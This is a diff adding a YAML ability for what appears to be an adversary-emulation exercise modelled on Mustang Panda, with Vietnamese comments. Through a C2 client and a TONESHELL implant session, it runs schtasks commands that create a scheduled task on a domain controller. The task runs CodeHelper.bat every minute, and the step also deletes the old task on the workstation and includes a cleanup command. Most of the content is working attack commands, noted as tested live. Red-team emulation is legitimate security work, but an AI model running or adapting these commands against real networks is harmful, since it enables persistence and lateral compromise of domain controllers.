@@ -1,0 +1,33 @@
+- name: MP-5b Scheduled task persistence
+  tactic: persistence
+  technique:
+    attack_id: T1053.005
+    name: Scheduled Task
+  description: T1053.005 - Scheduled task AccessoryInputServices (CodeHelper.bat moi
+    phut) tren DC qua schtasks /S (auth current-context, khong can creds); dong thoi
+    xoa task cu tren workstation (da test live OK)
+  repeatable: false
+  executors:
+  - name: sh
+    platform: linux
+    command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer;
+      VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo
+      "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID"
+      > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task
+      $VID ''{"id": 5, "taskNum": 55, "timeout": 150, "args": "cmd /c \"schtasks /Delete
+      /TN AccessoryInputServices /F & schtasks /Create /S \\\\#{dc.ip} /TN AccessoryInputServices
+      /SC MINUTE /MO 1 /TR C:\\Windows\\CodeHelper.bat /F\""}'' || exit 1; sleep 5;
+      python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum":
+      56, "timeout": 90, "args": "cmd /c \"schtasks /Query /S \\\\#{dc.ip} /TN AccessoryInputServices
+      /V /FO LIST\""}'' || exit 1; sleep 5;'
+    timeout: 300
+  cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py
+    "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo
+    qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task
+    $VID ''{"id": 5, "taskNum": 49, "timeout": 120, "args": "cmd /c \"schtasks /Delete
+    /S \\\\#{dc.ip} /TN AccessoryInputServices /F\""}'' || exit 1; sleep 3; echo ''cleanup
+    5b: da xoa scheduled task AccessoryInputServices tren DC (ngan CodeHelper chay
+    lap)''
+
+    '
+  id: 00000000-0000-4000-8000-000000000014
